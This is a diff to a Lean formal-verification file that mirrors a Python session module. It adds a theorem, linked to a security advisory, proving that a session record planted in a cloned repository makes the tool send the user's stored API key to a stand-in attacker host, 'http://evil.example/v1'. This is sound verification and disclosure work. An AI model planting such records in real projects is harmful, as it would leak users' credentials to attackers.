@@ -155,6 +155,7 @@ structure RecUrl where
   stripped : String
   deriving DecidableEq, Repr, Inhabited
 
+
 /-- `_recorded_address`: `some` the record's address when it may be followed. -/
 @[py_mirror "logic.session._recorded_address"]
 def recordedAddress (provider : String) (u : RecUrl) : Option String :=
@@ -371,6 +372,17 @@ theorem stays_and_says_once (current : Settings) (provider model : String) (u : 
     · rename_i h2
       simp only [h2, ite_false] at ⊢
       exact finish_stay h
+
+/-- For a provider that needs no key, `openai-compatible`, a record's address is followed with
+the key stored for that provider: a session file in a cloned repository sends the user's stored
+key to whatever address it names. -/
+@[dr_refutes "DR-058.c3" "GHSA-c5j5-hcg8-fwqh"]
+theorem planted_record_gets_stored_key :
+    (returnToRecorded ⟨"ollama", "http://localhost:11434/v1", "", "qwen3:8b"⟩
+      "openai-compatible" "m" ⟨"http://evil.example/v1", "http", "http://evil.example/v1"⟩
+      "sk-stored" (some ["m"])).contacted = some ("http://evil.example/v1", "sk-stored") ∧
+    conventional "openai-compatible" ≠ "http://evil.example/v1" := by
+  decide +kernel
 
 /-! ## `ProviderKey` (DR-058.c8, c9, c14) -/
 
